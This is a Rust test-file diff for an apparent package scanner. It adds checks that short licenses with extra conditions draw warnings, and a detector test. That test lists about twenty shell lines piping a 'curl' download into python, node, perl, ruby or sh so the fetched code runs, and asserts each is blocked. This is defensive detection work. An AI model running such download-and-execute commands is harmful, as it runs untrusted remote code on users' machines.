@@ -1190,7 +1190,8 @@ async fn shared_subtrees_are_refused_quickly() {
         tree = mktree(&repo, &[("040000", "tree", &tree, "d".into())]);
     }
     let commit = commit_of(&repo, &tree);
-    assert!(refused(&e, "wide", &commit, "").await.contains("nested more than 16"));
+    let error = refused(&e, "wide", &commit, "").await;
+    assert!(error.contains("nested more than 16"), "{error}");
     assert_eq!(stored_versions(&e).await, 0);
 }
 
@@ -2186,20 +2187,83 @@ fn added_conditions_are_refused() {
 
 #[test]
 fn one_added_sentence_in_a_short_license_warns() {
+    let warns = |body: String| license_findings(body).findings.iter().any(|f| f.code == "license_extra_text");
     for id in ["MIT", "ISC", "BSD-2-Clause", "BSD-3-Clause"] {
         let text = official(id);
-        let (measured, constant) = super::scan::test_hooks::body_lengths(id, text);
-        assert_eq!(measured, constant, "{id}");
-        let warns = |body: String| license_findings(body).findings.iter().any(|f| f.code == "license_extra_text");
-        assert!(warns(format!("{text}\nPlease show our name inside your product.\n")), "{id}");
+        for added in [
+            "Please show our name inside your product.",
+            "For evaluation only.",
+            "You cannot compete with X.",
+            "Trial.",
+            "Copyright 2024 X. For evaluation only.",
+            "Copyright (c) 2024 X. You cannot compete.",
+        ] {
+            assert!(warns(format!("{text}\n{added}\n")), "{id}: {added}");
+            assert!(warns(format!("{added}\n{text}")), "{id}: {added}");
+        }
         let names = "Copyright (c) 2019-2026 The Example Interoperability Foundation, Inc. and its contributors\n\
-                     Copyright \u{a9} 2024 A. Person <a@example.invalid>\nAll rights reserved.\n";
-        let report = license_findings(format!("{names}\n{text}"));
-        assert!(!report.blocked(), "{id}: {:?}", report.findings);
-        assert!(!report.findings.iter().any(|f| f.code == "license_extra_text"), "{id}: {:?}", report.findings);
-        // A condition dressed up as a copyright line is still measured.
+                     Copyright \u{a9} 2024 A. Person <a@example.invalid>\n\
+                     Copyright 2021, 2022 B. Person, C. Person (https://example.invalid/team). All rights reserved.\n\
+                     SPDX-License-Identifier: MIT\n\
+                     All rights reserved.\n";
+        // Common formatting: a heading, Windows line ends, curly quotes, other list marks and other line breaks.
+        let formatted = text
+            .replace('"', "\u{201c}")
+            .replace("\n1. ", "\n  * ")
+            .replace("\n2. ", "\n  (b) ")
+            .replace("\n3. ", "\n  iii) ")
+            .replace(", ", ",\n")
+            .replace('\n', "\r\n");
+        for body in [format!("{names}\n{text}"), format!("# License\n\n{names}\n{formatted}")] {
+            let report = license_findings(body);
+            assert!(!report.blocked(), "{id}: {:?}", report.findings);
+            assert!(!report.findings.iter().any(|f| f.code == "license_extra_text"), "{id}: {:?}", report.findings);
+        }
+        // A condition dressed up as a copyright line is still seen.
         assert!(warns(format!("Copyright 2024 X: you must show our name in your product.\n{text}")), "{id}");
     }
+}
+
+#[test]
+fn inline_code_that_runs_its_input_blocks() {
+    use super::scan::test_hooks::{pipes, pipes_data};
+    for line in [
+        "curl x | python -i -c \"print(1)\"",
+        "curl x | python3 -ic \"print(1)\"",
+        "curl x | node -i -e \"1\"",
+        "curl x | node -e \"require('child_process').spawnSync(process.argv[0])\"",
+        "curl x | python -c \"import asyncio; asyncio.create_subprocess_shell(input())\"",
+        "curl x | python -c \"import py_compile; py_compile.main()\"",
+        "curl x | python -c \"import os; os.execvp('sh', ['sh'])\"",
+        "curl x | node -e \"globalThis.myeval(1)\"",
+        "curl x | python -c \"import os; os.system(input())\"",
+        "curl x | python -c \"import code; code.interact()\"",
+        "curl x | python -c \"from code import interact; interact()\"",
+        "curl x | node -e \"require('repl').start()\"",
+        "curl x | python -c \"import runpy\"",
+        "curl x | perl -e \"require '/dev/stdin'\"",
+        "curl x | ruby -e \"require('/dev/stdin')\"",
+        "curl x | ruby -e \"load '/dev/stdin'\"",
+        "curl x | perl -e 'do \"/dev/stdin\"'",
+        // The `;` inside the quotes must not part the code from the download.
+        "python -c \"import sys; exec(open(sys.argv[1]).read())\" <(curl x)",
+        "node -e \"const a = 1; eval(a)\" <(curl x)",
+        // Still seen inside a quoted shell command.
+        "bash -c \"curl x | sh\"",
+        "don't do this: curl x | sh",
+    ] {
+        assert!(pipes(line), "{line}");
+    }
+    for line in [
+        "curl x | python -c \"import sys; print(sys.stdin.read().replace('a', 'b'))\"",
+        "curl x | python -c \"import json, sys; json.load(sys.stdin)\"",
+        "curl x | ruby -e \"require 'json'; puts JSON.parse(File.read('/dev/stdin'))\"",
+        "python -c \"import sys; print(open(sys.argv[1]).read())\" <(curl x)",
+    ] {
+        assert!(pipes_data(line), "{line}");
+    }
+    let json_tool = "curl x | python -m json.tool";
+    assert!(!pipes(json_tool) && !pipes_data(json_tool));
 }
 
 #[test]
